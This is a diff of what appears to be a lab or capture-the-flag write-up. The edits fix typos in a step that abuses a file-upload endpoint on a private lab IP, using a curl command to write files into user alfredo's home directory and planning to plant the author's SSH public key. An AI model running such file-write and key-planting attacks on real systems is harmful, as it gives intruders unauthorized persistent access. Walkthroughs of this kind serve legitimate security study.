@@ -132,7 +132,7 @@ But we can' execute it
 after many tries ww can wright into alfredo's ".ssh" directory by adding the full path to the file name
 
 ```bash
-curl -x --poxy=8082 -X POST http://192.168.217.249:33414/file-upload -F "filename=/home/alfredo/test.txt" -F "file=@test.txt"
+curl -x http://localhost:8082 -X POST http://192.168.217.249:33414/file-upload -F "filename=/home/alfredo/test.txt" -F "file=@test.txt"
 ```
 
 ![[Pasted image 20261229200620.png]]
@@ -141,7 +141,7 @@ We can confirm it by listing the files.
 
 ![[Pasted image 20261229200445.png]]
 
-so lets upload "autaurized_host" file containing my machine public key
+so lets upload "authorized_host" file containing my machine public key
 
 
 ![[Pasted image 20261229200918.png]]
